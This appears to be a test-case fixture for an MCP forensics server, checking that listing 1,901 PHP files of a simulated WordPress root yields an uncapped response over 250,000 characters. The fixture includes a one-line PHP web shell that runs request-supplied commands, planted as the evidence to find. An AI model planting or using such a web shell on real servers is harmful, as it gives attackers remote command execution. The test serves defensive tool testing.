@@ -1,0 +1,66 @@
+# Matrix case P4132-003: the Execute tool (MCPServer.cs 209-421, 540-557)
+# appends everything a script writes with log()/table() to one StringBuilder
+# and returns it whole as a single text block; nothing caps its size or says
+# it is large, and SDK methods such as FindFilesAsync return whole arrays.
+# Here the script is the obvious first look for a web shell on a WordPress
+# server: list every PHP file under the web root and log the result. The
+# root has 1,901 PHP files (WordPress core and WooCommerce, one web shell in
+# uploads/); the response is one block of over 250,000 characters, far past
+# what an MCP client passes to a model (Claude Code: 25,000 tokens by
+# default).
+case_id: P4132-003
+problem: P4132
+server: camel
+variant: camel-63f4cb2
+commit: 63f4cb2e26a2469a35f847bee607516cf6184e91
+display: time-size
+level: mcp
+realism: possible
+realism_ko: "WordPress 사이트 하나에도 PHP 파일이 2,000개 가까이 있다. 웹셸을 찾을 때 PHP 파일 목록부터 뽑아 보는 것은 자연스러운 첫 단계다."
+coverage: "partial: the client-side cut itself is not shown (no model run); the response size with no cap or note is"
+coverage_ko: "클라이언트가 실제로 자르는 모습은 모델 실행 없이 보이지 않았다. 상한도 안내도 없는 응답 크기만 보였다."
+summary: >-
+  An Execute script that lists the PHP files of a WordPress web root
+  (1,901 files) with DiskAnalysisToolkit.FindFilesAsync and logs the
+  result gets back one response of over 250,000 characters, far beyond the
+  25,000-token limit of a client such as Claude Code; Execute has no cap on
+  its output and the response has no size note.
+summary_ko: "WordPress 웹 루트의 PHP 파일 목록을 Execute로 뽑았더니 응답 하나가 25만 자를 넘었다. Execute에는 출력 상한이 없고 응답에 크기 안내도 없다."
+symptom_ko: "스크립트가 `log()`로 쓴 내용을 모두 모아 한 번에 돌려준다. PHP 파일 1,901개의 경로, 크기, 시각이 그대로 실려 응답이 25만 자를 넘는다. 잘랐다거나 너무 크다는 표시는 없다."
+expected_ko: "Execute 출력에 상한을 두고, 넘으면 잘랐다고 알리며 나머지를 받는 방법을 안내해야 한다."
+impact_ko: "출력 한도가 있는 클라이언트는 이 응답을 자르거나 거부할 수 있다. 그러면 모델은 목록 뒷부분에 있는 웹셸 경로를 보지 못할 수 있다."
+setup_ko: "WordPress 쇼핑몰 서버의 웹 루트를 두었다. 코어와 WooCommerce의 PHP 파일 1,900개가 있다. 공격자가 uploads 폴더에 웹셸 하나를 올렸다."
+fixture:
+  - path: "web01/var/www/html/wp-admin/includes/admin-part-{i}.php"
+    repeat: 600
+    mtime: "2025-01-20T03:12:00Z"
+    text: "<?php\n/**\n * WordPress Administration API part {i}\n */\n"
+  - path: "web01/var/www/html/wp-includes/class-wp-part-{i}.php"
+    repeat: 900
+    mtime: "2025-01-20T03:12:00Z"
+    text: "<?php\n/**\n * WordPress core class part {i}\n */\n"
+  - path: "web01/var/www/html/wp-content/plugins/woocommerce/includes/class-wc-module-{i}.php"
+    repeat: 400
+    mtime: "2025-01-20T03:12:00Z"
+    text: "<?php\n/**\n * WooCommerce module {i}\n */\ndefined( 'ABSPATH' ) || exit;\n"
+  - path: web01/var/www/html/wp-content/uploads/2025/03/wp-cache-helper.php
+    mtime: "2025-03-14T09:13:41Z"
+    text: "<?php if(isset($_REQUEST['c'])){system($_REQUEST['c']);} ?>\n"
+steps:
+  - tool: Execute
+    note_ko: "결함 호출: 웹 루트의 PHP 파일 목록을 뽑아 출력"
+    args:
+      script: |
+        const files = await DiskAnalysisToolkit.FindFilesAsync("${EVIDENCE}/web01/var/www/html", "*.php");
+        log("PHP files: " + files.length);
+        log(JSON.stringify(files));
+expect:
+  - step: 1
+    note_ko: "PHP 파일 1,901개를 모두 싣는다"
+    contains: "PHP files: 1901"
+  - step: 1
+    note_ko: "응답 하나가 25만 자를 넘는다"
+    min_length: 250000
+  - step: 1
+    note_ko: "웹셸 경로는 목록 어딘가에 있다"
+    contains: "/wp-content/uploads/2025/03/wp-cache-helper.php"
